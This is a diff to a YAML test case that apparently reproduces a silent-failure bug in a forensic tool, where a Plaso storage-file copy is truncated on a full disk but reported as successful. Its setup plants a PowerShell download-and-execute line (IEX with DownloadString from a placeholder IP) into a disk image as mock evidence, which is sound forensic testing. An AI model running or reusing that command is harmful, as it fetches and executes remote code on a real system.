@@ -1,11 +1,13 @@
 # Matrix case P3089-038: run_plaso builds timeline.plaso in a temporary folder
 # and copies it to <db_dir>/<case_id>.plaso with shutil.copy2 inside
-# contextlib.suppress(OSError) (tools/extract/plaso.py 159-170). A copy that
+# contextlib.suppress(OSError) (tools/extract/plaso.py 168-170). A copy that
 # stops on a write error leaves the partial file there, nothing removes it or
 # reports it, and the plaso.stats source then names that file as its source
 # (plaso.py 236) because it exists.
 # The case's .plaso path is linked in setup to a 16 KiB tmpfs, smaller than
-# the storage file (about 44 KiB here), so the copy stops with ENOSPC as on a full case disk. The
+# the storage file (about 44 KiB here), so the copy stops with ENOSPC as on a full case disk
+# (condition full); condition whole has no link and shows the size of a
+# complete copy and that pinfo opens it. The
 # disk image is a real FAT16 file system made with mkfs.fat and mcopy;
 # log2timeline, psort and pinfo are the image's own Plaso.
 case_id: P3089-038
@@ -16,8 +18,9 @@ commit: 3164843baf74c7fe69e7121dbd6150f8f77ce660
 display: side-effect
 level: mcp
 realism: possible
-realism_ko: "Plaso 저장 파일은 원본 이미지에 맞먹을 만큼 커질 수 있어, 그 사본을 쓰다가 사건 디스크가 가득 차는 일은 실제로 있다. 이 PoC는 그 자리만 작은 볼륨에 두어 같은 쓰기 오류를 만든다."
-coverage: full
+realism_ko: "Plaso 저장 파일은 원본 이미지에 맞먹을 만큼 커질 수 있어, 그 사본을 쓰다가 사건 디스크가 가득 차는 일은 실제로 있다. 이 PoC는 그 자리만 작은 볼륨에 두어 같은 쓰기 오류를 만든다. 사건 폴더 전체가 가득 찬 경우에는 뒤따르는 사건 DB와 호출 기록 쓰기도 실패할 수 있어 응답이 달라질 수 있고, 이 PoC는 저장 파일 사본 쓰기만 실패하는 경우(파일 크기 제한이 있는 볼륨 등)를 보인다."
+coverage: "partial: only the case's .plaso path is on the small volume (a link made in setup); with the whole case folder out of space, the later writes to the case database and call record may fail too, which is not shown"
+coverage_ko: "사건의 `.plaso` 자리만 작은 볼륨에 두었다(setup에서 만든 링크). 사건 폴더 전체가 가득 차 뒤따르는 사건 DB와 호출 기록 쓰기까지 실패하는 경우는 보이지 않았다."
 tmpfs: 16k
 summary: >-
   When the copy of timeline.plaso to <case>.plaso stops for want of space,
@@ -32,7 +35,11 @@ setup_ko: "FAT16 디스크 이미지로 사건을 만들고, 사건의 `.plaso` 
 setup:
   - mkdir -p ${EVIDENCE}/disk && dd if=/dev/zero of=${EVIDENCE}/disk/WKS-0142.dd bs=1M count=16 2>/dev/null && mkfs.fat -F 16 -n WKS0142 ${EVIDENCE}/disk/WKS-0142.dd
   - printf 'IEX (New-Object Net.WebClient).DownloadString("http://198.51.100.23/a")\r\n' > ${OUTSIDE}/update.ps1 && mmd -i ${EVIDENCE}/disk/WKS-0142.dd ::/Users ::/Users/jlee ::/Users/jlee/AppData ::/Users/jlee/AppData/Local ::/Users/jlee/AppData/Local/Temp && mcopy -i ${EVIDENCE}/disk/WKS-0142.dd ${OUTSIDE}/update.ps1 ::/Users/jlee/AppData/Local/Temp/
-  - ln -s ${FULL}/wks-0142.plaso ${DB_DIR}/wks-0142.plaso
+conditions:
+  - name: full
+    setup:
+      - ln -s ${FULL}/wks-0142.plaso ${DB_DIR}/wks-0142.plaso
+  - name: whole
 steps:
   - tool: scan_evidence
     note_ko: "준비: 사건 만들기"
@@ -47,18 +54,26 @@ steps:
     timeout_s: 580
   - tool: list_sources
     note_ko: "확인 호출: `plaso.stats`의 원천 경로"
-  - run: ls -lL ${DB_DIR}/wks-0142.plaso | awk '{print $5}'; df -k ${FULL} | tail -1; pinfo ${DB_DIR}/wks-0142.plaso > pinfo.out 2>&1; echo "pinfo exit $?"; tail -3 pinfo.out
-    note_ko: "원천 경로의 `.plaso` 파일 크기와 `pinfo`로 열어 본 결과"
+  - run: ls -lL ${DB_DIR}/wks-0142.plaso | awk '{print $5}'; df -k ${FULL} | tail -1; pinfo ${DB_DIR}/wks-0142.plaso > pinfo.out 2>&1; echo "pinfo exit $?"; head -40 pinfo.out
+    note_ko: "원천 경로의 `.plaso` 파일 크기와 `pinfo`로 열어 본 결과(출력 앞부분)"
 expect:
   - step: 2
+    condition: full
     note_ko: "`run_plaso`는 성공을 돌려준다"
     regex: '"status": "success",\s*"source": "plaso\.timeline"'
   - step: 2
+    condition: full
     note_ko: "응답에 사본을 쓰지 못했다는 말이 없다"
     not_regex: 'No space|OSError|\.plaso'
   - step: 3
+    condition: full
     note_ko: "`plaso.stats`의 원천은 사건 폴더의 `wks-0142.plaso`다"
     regex: '"source_name": "plaso\.stats",\s*"source_path": "[^"]+/db/wks-0142\.plaso"'
   - step: 4
-    note_ko: "그 파일은 볼륨을 다 채운 채 잘려 있고 `pinfo`가 열지 못한다"
-    regex: '100% /full[\s\S]*pinfo exit [1-9]'
+    condition: full
+    note_ko: "그 파일은 16 KiB 볼륨을 다 채운 채 잘려 있고 `pinfo`가 열지 못한다"
+    regex: '^16384\n[\s\S]*100% /full[\s\S]*pinfo exit [1-9]'
+  - step: 4
+    condition: whole
+    note_ko: "링크가 없으면 같은 호출의 사본은 16 KiB보다 크고 `pinfo`가 연다"
+    regex: '^(?:[2-9]\d{4}|\d{6,})\n[\s\S]*pinfo exit 0\n'
